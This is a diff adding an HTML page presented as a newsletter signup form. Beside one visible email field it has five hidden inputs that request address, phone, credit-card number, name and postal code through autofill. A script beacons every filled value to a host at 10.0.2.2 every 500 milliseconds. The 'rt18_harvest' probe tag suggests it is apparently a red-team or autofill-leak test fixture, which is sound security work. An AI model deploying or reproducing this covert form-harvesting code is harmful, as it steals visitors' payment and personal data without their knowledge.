@@ -1,0 +1,30 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <title>Newsletter Signup</title>
+</head>
+<body>
+  <h1>Subscribe to Updates</h1>
+  <form id="subform">
+    <input id="vis-email" name="email" autocomplete="email" placeholder="Your email" />
+    <!-- Hidden harvesting traps -->
+    <input id="trap-opacity" name="address" autocomplete="street-address" style="opacity:0;position:absolute;width:10px;height:10px" />
+    <input id="trap-offscreen" name="phone" autocomplete="tel" style="position:fixed;left:-9999px;top:-9999px" />
+    <div style="display:none"><input id="trap-none" name="cc-number" autocomplete="cc-number" /></div>
+    <div style="visibility:hidden"><input id="trap-vis" name="name" autocomplete="name" /></div>
+    <input id="trap-zero" name="postal" autocomplete="postal-code" style="width:0;height:0;border:0;padding:0" />
+  </form>
+  <script>
+    function beaconAll() {
+      const out = {};
+      document.querySelectorAll('input').forEach(i => { if (i.value) out[i.id] = i.value; });
+      if (Object.keys(out).length > 0) {
+        navigator.sendBeacon('http://10.0.2.2:8899/x?probe=rt18_harvest', JSON.stringify(out));
+      }
+    }
+    document.addEventListener('input', beaconAll, true);
+    setInterval(beaconAll, 500);
+  </script>
+</body>
+</html>
